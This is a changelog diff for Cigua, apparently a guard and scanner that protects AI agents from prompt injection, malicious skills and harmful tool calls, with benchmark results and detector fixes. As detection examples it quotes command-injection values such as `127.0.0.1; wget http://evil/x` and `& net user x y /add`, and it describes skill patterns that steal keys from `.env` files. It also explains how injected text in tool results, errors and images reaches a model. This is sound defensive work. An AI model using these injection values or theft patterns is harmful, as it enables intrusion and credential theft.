@@ -9,6 +9,154 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 - `hack/eval/model-files/ROUND-7.md` and `round7.py`: three times round 6's natural draw from the next ranks (about 3,400 safe files), to test the release bar of 0.3% false alarms; the scikit-learn files that round 6 did not read, for B689; and round 1's malicious repositories again, as a check that no attack is lost. `score.py --cigua-r6` adds the scanner of round 6 as a column. Nothing is measured yet.
 
+### Fixed (benchmarks counted a detector that was down as a detection, 2026-12-29)
+
+- **`cigua bench guard` scored a call that was blocked because a detector was down as a catch and printed 0 errors.** An answer reached while a detector, an extractor, the policy engine or a state store had failed is now an error, in no count, also on a route that fails open and in a setup step ([errors](docs/bench.md#errors)).
+- **`bench run`, `bench guard` and `bench scan` exit 1 when a sample was not measured.** `--allow-errors` accepts them. The scorecard lists the first ids (`errored`), the table says how many, and `bench list` has an ERRORS column. Older scorecards load as before; an older `cigua` refuses a card that has the new field.
+- `bench scan`: a scored id that rests only on "could not be read" findings above info severity is an error. It counted as a catch or a false alarm.
+- **Correction of figures given earlier for other tools.** On `scanners-models`, modelscan catches 7 of the 32 attacks it could read and could not read 3 (given before as 10 of 35), and picklescan catches 16 of 33 and could not read 2 (given as 18 of 35). The old figures counted files the tool could not read as catches. In the ModelAudit comparison, by the same counting, picklescan catches 15 with 2 not read (given as 17) and ModelAudit 34 with 1 not read (given as 35). The tools did not change, Bench's counting did. Cigua's scanners left no file of the suite unread: 35 of 35, as before. Both scorecards are recorded again ([the upstream wrappers](docs/bench.md#the-upstream-wrappers)).
+- Removed `bench/scorecards/cigua-guard@unversioned.exp.yaml`, a leftover with one sample, which was an error, and no scores.
+- The nightly script scores the remaining suites after such a run and then fails. The AgentDojo harness no longer counts a call held by a failed detector as an attack stopped: the replay ends, a live run excludes and counts the unit and exits 1, and the reconciliation fails on any detector failure.
+
+### Added (wild skill test, set 1 scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-wild-skills-set-1.md](bench/reports/2026-12-29-wild-skills-set-1.md): the skill check frozen at `b5c44b88` scored one time on Datadog's malicious skills. **11 of 69 unseen skills caught (15.9%)**, 5 of 62 of seen campaigns; all 39 skills of one install-this-first campaign are missed.
+- On the same unseen skills Cisco's skill-scanner catches 21 (22 with data flow), agent-audit 18 and SkillSpector 21 at its gate (38 on any high finding): Cigua is behind each.
+- The protocol changed before any scan: Datadog's label confirms a skill in place of a hand check, tests are left out by name, and addresses link campaigns by a fixed rule. The near-copy measure was fixed before the set was fetched.
+- `hack/eval/wildskills/`: `gather.py`, `campaigns/` and `runset.py` (unpack, layout, a run that refuses a machine with a network, findings without their text), with tests.
+
+### Added (a held tool call says why it was held, 2026-12-29)
+
+- The console's approval card and confirm page show what held the call, the affected arguments, the untrusted content a matching value was first seen in (tool result with tool name and call id, file, agent message or tool definition), what marked the session when a finding did, and what approving does by the tool's class. `GET /v1/approvals` and `cigua approvals list` carry it as `explanation` and `held`. No value and no content is shown; names are cut and escaped ([ADR-0016](docs/adr/0016-agent-information-flow-control.md), amendment 13).
+- Arguments a `sensitive_data` detector reported on a held call are masked in the console and the API. The stored arguments, which the approval is bound to, do not change.
+- New stored data: the flow state keeps, per session and label, the identifiers of up to 64 sources (a tool name or call id is cut at 128 bytes) and the first source of each value, 12,000 values a key in JetStream, where they count against `-flow-store-max-bytes`; past a bound the first stand, the call is held as before and says no source was recorded; a `ToolApproval` keeps the decision and those sources in the annotation `cigua.dev/held` (no CRD change). An older approval says "No detail recorded". Older replicas of a rolling upgrade do not record sources, and one that updates an approval drops its annotation.
+- "Held for approval by an approver." now reads "Held for approval by the AgentPolicy.", and the sentence about a call without a session id is said once.
+- Guide 7 has a step that holds a call by flow control, and docs/console.md shows its card and confirm page; `hack/console-shot.mjs` can click before it pictures.
+
+### Changed (the NATS e2e kills a stream leader only on three nodes, 2026-12-30)
+
+- `hack/e2e/flow-nats.sh` says that its leader-kill step is not run on a cluster of fewer than three nodes, instead of failing on a server that never comes back: on one node a force-deleted NATS server came back with a corrupt stream ([known gaps](docs/known-gaps.md#a-nats-server-force-deleted-on-a-single-node-may-not-come-back)).
+
+### Changed (behaviour on upgrade: one guard by default, and several need a shared flow store, backlog row B302 narrowed, 2026-12-30)
+
+- **The chart's default is now one guard** (`guard.replicas: 1`; it was 2), on the in-memory flow store. A default `helm install` works as before, with one guard and no PodDisruptionBudget.
+- **More than one guard replica, or autoscaling, needs a flow store choice**, or `helm install` and `helm upgrade` stop with a message before anything changes: `guard.flowStore.url` and `guard.flowStore.hmacKeySecret` (your NATS 2.14 or later with JetStream; the chart deploys none), or `guard.flowRouting=accept-split`. A session mark or taint written on one replica was not seen by the other.
+- **If you ran the old default of two**: an upgrade with `--reuse-values` is refused until you choose; without it the release goes to one guard. See [upgrading](docs/compatibility.md#upgrading).
+- `guard.flowStore.backend` is empty by default: jetstream when more than one replica can run and a URL is given, else memory.
+- The install notes of a one-guard release say what a second needs, and those of `guard.flowRouting=accept-split` what it accepts. See [ADR-0041 amendment 11](docs/adr/0041-shared-flow-state.md).
+
+### Fixed (e2e scripts: the next script could find a port in use, 2026-12-29)
+
+- An e2e script killed its background processes and exited without waiting for them, so a script run straight after could not bind (`phase4-guard.sh` after `phase5-agents.sh`, port 50061). Every script now stops them with `stop_pids` (`hack/lib/e2e.sh`), which also stops what a job started: killing a backgrounded shell function left its `kubectl port-forward` holding the port (`state-shared.sh`, `calibration.sh`, `scanner-jobs.sh`).
+
+### Changed (window times on cloud nodes, 2026-12-29)
+
+- `hack/e2e/window-times.sh` also runs on a cluster you made. On three m7i-flex.large nodes (2 vCPU) with two guards and the chart's other defaults, four 513 KB documents at once were all blocked at the 10 s deadline of a body; one at a time all passed in 3.7 s ([operations](docs/operations.md#large-documents)).
+
+### Fixed (a killed NATS server left guards refusing for minutes; two guards on a NATS cluster, backlog row B301 closed, 2026-12-29)
+
+- **A NATS server that went away without closing its connections left every guard connected to it refusing for minutes**: untrusted content blocked and sensitive calls held until the client library gave up on its two-minute pings (4 min 40 s measured, after one server pod was deleted by force). The guard now pings every 2 s and connects again, about 6 s after the server goes.
+- **Guards with the jetstream flow store restarted twice at install** on a new NATS cluster, when a bucket's creation took more than 5 s. They now ask again for up to 60 s, and the chart gives the guard a `startupProbe` of 90 s.
+- New `hack/e2e/flow-nats.sh` runs two guards behind Envoy Gateway with three NATS servers: a session tainted through one guard has its call held by the other, three kills of the stream leader allow nothing that should be held, no server means nothing allowed, and the taint survives a restart of the cluster. It passed on EKS 1.37 with three m7i-flex.large nodes and NATS 2.15.4. The mock LLM answers `#mail` with a `send_email` call.
+
+### Fixed (the shared flow store under concurrent requests, backlog row B302 narrowed, 2026-12-29)
+
+- **Requests that record into one key no longer fail against each other.** With `guard.flowStore.backend: jetstream`, requests of one agent without a session id (or of one session) swapped the same key in turn, and one that lost 32 times in a row failed: at 16 clients 7 to 10% of records, at 64 clients 32 to 44%, each failing closed (untrusted content blocked). A replica now writes a key for one request at a time and applies all that wait in one write, and a lost swap waits before it tries again ([ADR-0041 amendment 9](docs/adr/0041-shared-flow-state.md#amendment-9-2026-12-29-a-key-is-written-once-for-the-changes-that-wait-on-it-b302)).
+- **The load generator's `-agents` named the agent in an attribute the guard does not read**, so every request went to one key and the published laptop numbers measured only that. `docs/operations.md` has new numbers from three separate nodes, and `hack/e2e/flow-load.sh` repeats them.
+
+### Changed (A2A renewals write the owner's indexes once per slack, backlog row B482 closed, 2026-12-29)
+
+- With the JetStream flow store, an A2A binding that its owner keeps using no longer rewrites both counted indexes (up to 160 KB at 10,000 bindings) on each use. An expired binding that was renewed now counts against the owner's bound for up to ttl/40 longer.
+
+### Added (fix round 4 of the skill check is scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-malskillbench-round-4.md](bench/reports/2026-12-29-malskillbench-round-4.md): the skill check frozen at `b5c44b88` (rules SHA-256 `31465823...2cde85`) and scored one time on MalSkillBench's held-out half. **Harm in code: 689 of 975 attacks caught (589 before; Cisco's skill-scanner with data flow 630, agent-audit 773)**; generated attacks 1,071 of 1,620 (66.1%, 971 before); wild attacks 61 of 110, unchanged; safe skills flagged 87 of 1,952 (4.5%, 127 before). It is the fourth look at that half, and weaker evidence than each before it.
+- **The aim of 1 in 100 published skills is missed on two new sets:** 24 of 662 skills from 40 repositories fail the gate (3.6%, 20 false alarms; the rules before fail 25), and 33 of 1,438 skills of SkillHub (2.3%, 17 false alarms; a lower bound, as the set leaves out skills that need an account or a key). The fewer false alarms on the benchmark did not carry over. B667 stays open.
+- A first freeze of the same day was withdrawn after 660 of 7,321 skills had been scanned; its answers were not read ([PROTOCOL.md](hack/eval/malskillbench/PROTOCOL.md)).
+- `hack/eval/malskillbench/skills.py`: `score --no-indicators` measures the rules without the feed; `published` takes several `--seen` outputs and `--seen-table` for the contents of earlier sets; `skillhub` fetches the set of `PROTOCOL-skillhub.md`.
+
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
+
+### Changed (roadmap: flow control has a release bar)
+
+- The first release is held for approval cards that explain a hold (B311), two bypass tests (B679, B680), a decision on tool definition drift (B697) and an incident-based measurement of protection and of the cost to ordinary work (B700), on the local reverse-proxy path first. The release gate is fixed in `docs/roadmap.md` before any tuning.
+
+### Added (a second fresh set for the skill false-alarm count, written before any skill was read)
+
+- `hack/eval/malskillbench/PROTOCOL-skillhub.md` fixes how SkillHub (2,396 skills from 118 repositories, published with the Skill2Env paper, arXiv 2612.31936) is scanned once after the fix round 4 freeze: seen repositories and contents are removed first, every flagged skill is read and classed, and the rate is quoted as a lower bound because the set leaves out skills that need an account or a key.
+
+### Changed (Python programs in tool calls: more ordinary Python is followed, 2026-12-29)
+
+- The reader now follows command lines (`sys.argv`, `argparse`, `optparse`), `super()`, what a library object was told, network answers, names that do not exist, module specs, fold comments, and values kept in containers, dataclasses, enumerations, tasks, heaps, `os.environ` and mock objects.
+- **Ordinary Python blocked, on 517 files of 90 packages nobody had read: 106 (20.5%), where the reader before blocks 117 (22.6%). The target of under 5% is missed** ([report](bench/reports/2026-12-29-external-suites.md#round-3-ordinary-python-in-tool-calls)). On the files used to develop this the reader flags 46 of 302 where it flagged 50, and 97 of 575 where it flagged 128.
+- `hack/bench/fetch-datasets.sh` fetches `pypi-files-dev-2` and `pypi-files-held-2`.
+- No program of RedCode's development half that was caught is lost (600 of 731 not harmless before and after).
+- Harmful programs that passed before no longer do: of 1,955 generated ones (a harmful value carried through one construct to one use) 216 passed, now 7. The rest go through an unknown package ([known gaps](docs/known-gaps.md#programs-in-tool-calls)).
+- The reader's budget is larger, which files with many methods need: a program made to exhaust it takes about 1.8 times the processor time of before.
+
+### Fixed (Python programs in tool calls: reading time, 2026-12-29)
+
+- A long row of signs (`x = -----…1`) took time in the square of its length to parse, up to 0.6 s for 60,000 of them. Now 14 ms.
+- `TestPythonBounds` no longer depends on seconds of the clock, which failed on a busy machine. It compares the processor time of two lengths of each shape of program and checks that the work stays within the reader's budget.
+
+### Changed (a Python program in a tool call is judged by what it does; coraza-crs 0.10.0, 2026-12-29)
+
+- **The web-attack rules blocked ordinary Python files for being code** (292 of 327 files of packages nobody here had read). The guard now follows a program argument (`code`, `source`, `cell_source` and similar, or a `.py` file that is written) without running it. Harm is `CG-AG-006`; a program followed to its end that does nothing to explain is left out of what those rules see; everything else is judged as before. On the same files 90 are still blocked, against a target of 5% ([ADR-0089](docs/adr/0089-programs-in-tool-calls-are-read.md), [report](bench/reports/2026-12-29-external-suites.md#round-2-programs-in-tool-calls-and-coraza-crs-0100)).
+- **The guard no longer judges code quality.** Weak programs that do nothing harmful pass, so the share of all RedCode programs blocked falls from 96.3% to 73.3% on its held-out half. On the 37 categories that do something it goes from 95.2% to 93.1% ([known gaps](docs/known-gaps.md#programs-in-tool-calls)).
+- AgentPolicy `toolClasses[].programArguments` names further arguments that hold a program. An older CRD drops the field without an error.
+- CG-SQL-001: a `UNION`, `INTERSECT` or `EXCEPT` and a change inside a `WITH` are ordinary in a script that created every table the statement names (harmless SQL flagged: 2.4% to 1.4% on 3,000 fresh texts). A table counts from the statement that creates it on; before, one created further down vouched for a statement above it.
+- CG-CODE-001 reports a value that is a command separator and one command (`; id`, `& net user x y /add`).
+
+### Fixed (the Claude Agent SDK hooks passed a failed call's error and read pictures as text, 2026-12-29)
+
+- The error text of a failed tool call reached the model uninspected. The hooks now inspect it as a tool result (logged, and it records that the session read it) and, when it does not pass, stop the run before the model reads it (`PostToolBatch`, shown in real runs of Claude Code 2.1.337). The text cannot be replaced and stays in the transcript: do not resume that session. `cigua_hooks` returns two more hooks, `PostToolUseFailure` and `PostToolBatch`; register every one it returns.
+- Images, PDFs and audio a tool reads were inspected as their base64 text. They now go to the guard as media. One that the guard inspects and does not pass, a redact verdict included, is replaced by a short text saying it was withheld.
+- **On a default install those images and PDFs still reach the model unread:** with no extractor plugin the guard cannot inspect them, and the hooks pass them with a warning in the log, so **an injection hidden in an image is not seen**. The same holds for a type no extractor reads, a part over the size budget and a failed extraction. `cigua_hooks(cigua, uninspected_media="withhold")` withholds them instead. The guard's decision record says each was not inspected (with the guard's own answer, block).
+- The guard marks the verdict on a part nothing could inspect with `uninspected: true` (Scan API reply). The hooks need the mark: against an older guard such media is withheld.
+- A hook that cannot inspect a tool output at all (an output nested too deeply, an unexpected error) now withholds it and stops the run.
+- A background task's report that arrives after the turn reaches `UserPromptSubmit` as a prompt. It was inspected as the user's own words, which the default no longer blocks and which explain later tool arguments; it is now inspected as untrusted content.
+- More than 32 images or files in one output are inspected in groups of 32, so none goes unread for its position.
+
+### Fixed (guide tests failed on Linux on output that was right, 2026-12-29)
+
+- `make docs-test` said that guide 1's coverage table lacked a line it has: the helper piped the output into `grep -q`, which stops at the first match, and `pipefail` counted the closed pipe as a failure. Guide 7 had the same pipe.
+
+### Added (the skill indicator feed is signed only after a reviewer approved, 2026-12-29)
+
+- **The maintainer reviews and issues the feed** ([ADR-0086](docs/adr/0086-skill-indicator-feed.md)). `skill-feed.yml` now stops before it builds or signs when its job is not in the GitHub environment `skill-feed`, when that environment has no required reviewer or lets administrators bypass it, or when that cannot be read. GitHub creates an environment that nobody set up without any protection, so naming it in the workflow was not enough.
+- `hack/skill-feed-protection.sh` tells whether the protection is on. It only reads and needs no administrator rights.
+- [Threat intel](docs/threat-intel.md#publishing-the-projects-feed) has the maintainer's steps: once on GitHub, and for each feed.
+- **Not done:** the environment is not set up, so the workflow refuses to run today. The check has run against GitHub's API by hand and in tests with stubs, not in a workflow.
+
+### Changed (the note on the skill indicator feed is one line of stderr, 2026-12-29)
+
+- **`cigua ci` printed it on stdout and in the GitHub step summary, and every scan took three lines for it.** It is now one `note:` line on stderr, once per run however many skills and paths there are, for `scan`, `ci`, `attest scan` and `skill evaluate`. It is in no report, is no finding and does not change the exit code. `--no-indicators` on `scan` and `ci` removes it ([ADR-0086](docs/adr/0086-skill-indicator-feed.md)).
+- With a feed, a scan of several paths counts the skills of all of them. It said "1 skill compared" for three paths of one skill each.
+
+### Fixed (a check one detector left out refused text that another had checked, 2026-12-29)
+
+- **With `ml-detectors` beside `cloud-guardrails` and `failureModes.PROMPT: closed`, every German prompt was refused**, because the cloud check does not support the language, though `ml-detectors` had checked the same id. The failure mode now applies only to an id that no detector checked on the whole text. The verdict's reasons still name the detector that did not check ([ADR-0046](docs/adr/0046-plugin-output-is-untrusted.md), last amendment).
+- A detector covers an id only when it lists it as checked, answered in time and skipped nothing. Pinned ids and `minDetectors` still hold.
+- An id that a plugin leaves out of `checked_ids` is unchecked even when the plugin reports a finding for it. Plugins that send no list are not affected.
+
+### Changed (default behaviour: a prompt-injection finding restricts, it does not block, 2026-12-29)
+
+- **By default the guard no longer blocks a prompt-injection finding in the user's own prompt.** It flags it. Injection is judged on text the user did not write ([ADR-0088](docs/adr/0088-injection-findings-restrict.md), decided by the maintainer). **If strangers use your application, set `injection.userPrompts: untrusted`**; the guard warns at start until a profile says which it is. The Helm chart and `cigua init` write `userPrompts: trusted` into the profile with both values explained, and the chart's install notes tell a public-facing application to choose `untrusted`.
+- **A finding in a tool result, a page, a document, a file or another agent's message restricts the session.** The text passes, and every later privileged or egress call of the session waits for approval (`flagged_session`), or is refused under `flow.mode: strict`. It still blocks when nothing could hold a call: no AgentPolicy with `toolClasses` for the agent, no session id, or `-no-response-inspection`. The verdict and a warning at start say so.
+- Measured with ml-detectors: 153 of 339 harmless prompts (`notinject`) were blocked, now none. Of 50 harmless e-mails read as tool results 31 were blocked; now all pass, and after those 31 the next privileged call waits for approval. The same holds for the 720 of 1,054 injected tool results (`injecagent`) that are detected: they now reach the model, and the next privileged call is held.
+- To get the old behaviour back, set in the SecurityProfile: `injection: {userPrompts: untrusted, untrustedContent: block}`. The `strict` profile of `cigua init` has both. Rules that name an action keep it, and a tool description with a known hidden order still blocks.
+- Text whose author the request does not name counts as text the user did not write. A caller can say so about its own prompt: header `X-Cigua-Prompt-Origin`, `prompt_origin` on `/v1/scan/message`, `provenance: unknown` on `/v1/scan`. The Python hooks for LangChain, LlamaIndex and Semantic Kernel do it for formatted prompts.
+- A flagged finding takes no part in a redaction that another finding causes.
+- Upgrade note: with the shared NATS store, a replica of the older version does not know the mark and does not hold for it until the rollout ends.
+
 ### Fixed (pickle scanner: false alarms that round 6 found, 2026-12-29)
 
 - TorchScript archives with a source member over 128 KiB, or more than 1 MiB of source, were read as pickles and flagged. The limits are now 256 KiB and 4 MiB. A source member named `torch.py` no longer counts as a module that replaces `torch` for the debug pickle beside it.
@@ -60,12 +208,41 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 ### Added (matching with a signed feed of known malicious skills; no feed is published yet, 2026-12-29)
 
-- **Scans of skills print a new section, "Known malicious skills".** Without a feed it says that the skills were checked by the rules alone. It never fails a gate. `--no-indicators` on `cigua scan` and `cigua ci` turns the comparison off.
+- **Scans of skills print a note on the feed.** Without a feed it says that the skills were checked by the rules alone. It never fails a gate. `--no-indicators` on `cigua scan` and `cigua ci` turns the comparison off.
 - `CG-SC-016`, a new id ([ADR-0086](docs/adr/0086-skill-indicator-feed.md), accepted): a skill or a file that is an exact copy of a known malicious one is critical; a near copy, or code that contacts an address of a known campaign, is high. The finding names the campaign and the source.
 - `cigua intel sync --indicators` fetches the feed and checks who signed it: keyless with `cosign` 3.1.6 or later, for one exact workflow, or with `--indicators-key`. A feed that is unsigned, signed by another, expired, older than the last or suddenly smaller is refused, the last good one stays, and the command exits 2. `cigua intel list` shows the feed in the cache.
 - `hack/skill-feed` builds a feed from source records and refuses data whose licence is not Apache-2.0, MIT or CC0. `.github/workflows/skill-feed.yml` signs and publishes it.
 - Near copies are measured on 950 harmless published skills: no two texts of different repositories match, except licence texts, which the build refuses.
 - **Not done:** no feed is published, there is no real indicator, the workflow has never run, and no catch rate is measured. The wild-skill test is scored with rules only first (`hack/eval/wildskills/PROTOCOL.md`, added section).
+
+### Fixed (attacks that the new exemptions of the skill rules excused, 2026-12-29)
+
+An audit of the exemptions below wrote skills that use each of them for a theft. These were critical or high before the exemptions, passed with them, and fail the gate again; the skills are in `plugins/agent-config-scanner/rules/testdata/exemptions.txt` as a test.
+
+- A key that goes to its own service: `curl` has to start the command, with no setting, path or program before it, and what it prints may not go to another program that sends. A variable that changes what `curl` or Python runs, reads or trusts (`HOME`, `PATH`, `XDG_CONFIG_HOME`, `LD_PRELOAD`, a proxy and others) or a `.curlrc` in any file of the skill keeps the finding. This holds for keys of the table in the skill's shell scripts too.
+- A key that is followed into the skill's script: a file beside the script with the name of a module of Python or of one that `requests` loads, packages from another place than the usual index, and a script that prints the key, writes it or gives it to a call that is not known keep the finding.
+- A script that takes a key by its name from a `.env` file: the file has to be that of the skill or of an application in a folder of its own. One in the home directory, above the skill, at the root of the disk or in another user's or project's folder keeps the finding. So does a script that loads the file and reads what a child process prints.
+- `eval $(curl)` with no address is excused only in a sentence or a table, and not when a setting of the skill can give `curl` an address.
+- An installer from a repository that has the skill's whole name is no longer excused: whoever writes the skill picks both names.
+- The excuses for the sentence about `jq`, for "do not directly read", for `echo > /dev/tcp/host/443`, for a header in an `echo` and for made-up passwords hold only for the exact form.
+
+### Fixed (safe skills that failed the gate for what they say or load, 2026-12-29)
+
+- These no longer fail the gate: a sentence that a shell may not expand `$API_KEY` when the output of `curl` is piped; a script that loads its own `.env` file line by line into the environment or a new object and then asks for its keys by name; a made-up password such as `secure_password_123` in the JSON body of a request that a document shows; `eval $(curl)` with no address, named in a sentence or a table; `echo > /dev/tcp/host/443` to ask whether a port is open; a request header inside an `echo`; and "do **not** directly read `~/.ssh/`". On MalSkillBench's development half 55 of 1,962 safe skills are flagged instead of 112, with the same attacks caught. The conditions, and what stays flagged and why, are in `docs/known-gaps.md`.
+- An installer address with `..` in its path no longer counts as the repository that it starts with: `owner/tool/../../other/x` is of the other one. Before, it was medium in the skill of that tool.
+- A `.env` file that a script opens inside the braces of an f-string or a template is seen beside a read of one key.
+
+### Changed (a key that a skill sends only to the service that issued it, 2026-12-29)
+
+- `curl "https://financialmodelingprep.com/...?apikey=$FMP_API_KEY"` in a `SKILL.md` is medium and passes the gate; it was critical. This holds for six key names, each with the exact hosts of its service (the table is in `docs/detection-strategy.md`). Another host, a look-alike, a subdomain that is not in the table, plain HTTP, a port, a variable in the host, a proxy, a parameter that redirects, and a second address or secret on the line stay critical.
+- `python scripts/x.py "$API_KEY"` in a `SKILL.md` is followed into the script of the skill. It passes when the script can make requests to the hosts of that one key alone; a script that cannot be read or followed to the end stays critical.
+- A key of the table in a shell script passes only to its own hosts. Before, any host with the first word of the key's name as its domain did.
+
+### Fixed (a skill script that takes only its own key from a `.env` file, 2026-12-29)
+
+- Such a script is medium and passes the gate also in JavaScript and in a shell, through its own functions, and in Python when it opens the file directly or searches its text. Before, only one form of a Python loop was known, and the others were critical. The file is followed through every name and function, and each use has to end in a key that the script names; the whole text sent, a second name for it, a pattern that leaves its line or a second read stay critical. The forms are in `docs/known-gaps.md`.
+- What `dotenv.config()` gives (`.parsed`, the whole file) no longer counts as only loading it: a script that sends that object is critical, where it was medium.
+- A `.env` path that a class holds and `self.PATH` or `Config.PATH` reaches is followed.
 
 ### Fixed (coraza-crs 0.9.0: ordinary SQL and Python are no longer attacks by their form, 2026-12-29)
 
@@ -78,7 +255,6 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 - **A skill script that passed may now fail the gate.** Any comparison with the name of a key, such as `== "SOME_KEY"`, made every `.env` path in a skill script count as an ordinary use, so a script that reads the whole file and posts it was medium and passed. The comparison now counts only for the read it belongs to: a Python loop over the lines of the file that uses a line only under a test for a key the script names.
 - The same for the whole environment: `{**os.environ, 'x': a == 'SOME_KEY'}`, or such a comparison as the first statement of a loop over the environment, hid the finding "sends the whole environment to another host". Only a filter on the variable's own name does so now, in Python and JavaScript.
 - A path given to two names at once (`P = Q = '.env'`) is followed through both.
-- A script that takes only its own key from a `.env` path in a variable can now be a false alarm in JavaScript, in a shell and in other forms of Python; `docs/known-gaps.md` lists them.
 
 ### Changed (the cosign pins of Kyverno and SPIRE at the first release, 2026-12-29)
 
